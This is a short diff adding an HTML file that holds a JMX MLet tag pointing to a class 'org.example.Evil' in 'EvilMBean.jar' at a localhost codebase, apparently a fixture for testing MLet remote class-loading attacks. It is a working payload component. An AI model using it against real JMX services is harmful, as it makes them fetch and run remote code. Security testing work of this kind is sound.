@@ -1,0 +1,8 @@
+<html>
+    <mlet
+    code="org.example.Evil"
+    archive="EvilMBean.jar"
+    name="org.example:name=Evil"
+    codebase="http://localhost:1883/">
+    </mlet>
+</html>
